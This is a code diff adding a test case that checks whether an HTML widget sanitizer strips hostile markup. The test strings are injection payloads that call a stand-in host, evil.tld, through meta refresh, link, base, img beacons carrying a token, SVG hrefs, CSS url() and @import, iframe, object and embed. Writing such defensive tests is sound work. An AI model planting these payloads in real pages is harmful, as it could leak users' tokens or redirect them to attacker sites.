@@ -66,6 +66,25 @@ test('DesktopCustomizationStore starts clean on Day 0, persists orb_appearance &
       /javascript:/i,
     );
 
+    const exfilAttempt = sanitizeCustomWidgetHtml(
+      [
+        '</style></head><meta http-equiv="refresh" content="0;url=https://evil.tld/r">',
+        '<link rel="stylesheet" href="https://evil.tld/leak.css">',
+        '<base href="https://evil.tld/">',
+        '<img src="https://evil.tld/exfil?tok=123">',
+        '<img src="data:image/png;base64,AAAA">',
+        '<svg><image href="//evil.tld/svg" xlink:href="https://evil.tld/xl"/></svg>',
+        '<div style="background:url(https://evil.tld/bg.png)">ok</div>',
+        '<style>@import "https://evil.tld/imp.css"; .box{background:url(//evil.tld/x)}</style>',
+        '<iframe src="https://evil.tld/f"></iframe><object data="https://evil.tld/o"></object><embed src="https://evil.tld/e"/>',
+      ].join(''),
+    );
+    assert.doesNotMatch(
+      exfilAttempt,
+      /evil\.tld|<meta\b|<link\b|<base\b|<iframe\b|<object\b|<embed\b|<\/style|<\/head|@import/i,
+    );
+    assert.match(exfilAttempt, /data:image\/png;base64,AAAA/);
+
     await deskTool.execute({ action: 'remove_widget', id: 'umbriel-stats' }, DUMMY_CTX);
     assert.equal(store.getState().widgets.length, 1);
 
